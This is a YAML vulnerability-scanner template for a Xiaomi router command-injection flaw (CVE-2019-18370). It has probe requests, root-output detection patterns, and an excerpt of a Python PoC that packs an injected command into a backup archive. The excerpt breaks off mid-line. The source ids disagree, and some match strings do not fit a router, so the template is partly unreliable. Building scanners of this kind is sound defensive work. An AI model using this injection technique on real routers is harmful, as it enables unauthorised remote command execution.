@@ -1,0 +1,153 @@
+Id:
+VulnIde: 'vuln-Tss-6165'
+Name: '小米 路由器 c_upload 远程命令执行漏洞 CVE-2019-18370'
+CVEId: 'CVE-2019-18370'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/luci/;stok={}/api/misystem/c_upload'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/cgi-bin/luci/;stok={}/api/xqnetdetect/netspeed'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】小米 路由器 c_upload 远程命令执行漏洞 CVE-2019-18370
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E小米 路由器 c_upload 远程命令执行漏洞 CVE-2019-18370%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3E小米路由器存在接口，备份文件是tar.gz格式的，上传后tar zxf解压，所以构造备份文件，可以控制解压目录的文件内容，结合测试上传下载速度功能的sh脚本执行时读取测试url列表文件，并将url部分直接进行命令拼接执行。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E小米 路由器
+  %3C/pre%3E
+  %3Ch2%3E网络测绘%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="小米路由器"
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E登录页面%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719665062793508.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E验证POC%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eimport os
+  import tarfile
+  import requests
+  # proxies = {"http":"http://127.0.0.1:8080"}
+  proxies = {}
+  ## get stok
+  stok = input("stok: ")
+  ## make config file
+  command = input("command: ")
+  speed_test_filename = "speedtest_urls.xml"
+  with open("template.xml","rt") as f:
+   template = f.read()
+  data = template.format(command=command)
+  # print(data)
+  with open("speedtest_urls.xml",'wt') as f:
+   f.write(data)
+  with tarfile.open("payload.tar.gz", "w:gz") as tar:
+   # tar.add("cfg_backup.des")
+   # tar.add("cfg_backup.mbu")
+   tar.add("speedtest_urls.xml")
+  ## upload config file
+  print("start uploading config file ...")
+  r1 = requests.post("h
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11892）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111892
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719665062793508.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240629/1719665062197949.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 小米 路由器 c_upload 远程命令执行漏洞 CVE-2019-18370
+    Description: |
+      【语料描述】小米 路由器 c_upload 远程命令执行漏洞 CVE-2019-18370
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E小米 路由器 c_upload 远程命令执行漏洞 CVE-2019-18370%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3E小米路由器存在接口，备份文件是tar.gz格式的，上传后tar zxf解压，所以构造备份文件，可以控制解压目录的文件内容，结合测试上传下载速度功能的sh脚本执行时读取测试url列表文件，并将url部分直接进行命令拼接执行。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E小米 路由器
+      %3C/pre%3E
+      %3Ch2%3E网络测绘%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="小米路由器"
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E登录页面%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240629/1719665062793508.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E验证POC%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eimport os
+      import tarfile
+      import requests
+      # proxies = {"http":"http://127.0.0.1:8080"}
+      proxies = {}
+      ## get stok
+      stok = input("stok: ")
+      ## make config file
+      command = input("command: ")
+      speed_test_filename = "speedtest_urls.xml"
+      with open("template.xml","rt") as f:
+       template = f.read()
+      data = template.format(command=command)
+      # print(data)
+      with open("speedtest_urls.xml",'wt') as f:
+       f.write(data)
+      with tarfile.open("payload.tar.gz", "w:gz") as tar:
+       # tar.add("cfg_backup.des")
+       # tar.add("cfg_backup.mbu")
+       tar.add("speedtest_urls.xml")
+      ## upload config file
+      print("start uploading config file ...")
+      r1 = requests.post("h
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11892）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11892)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11892). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
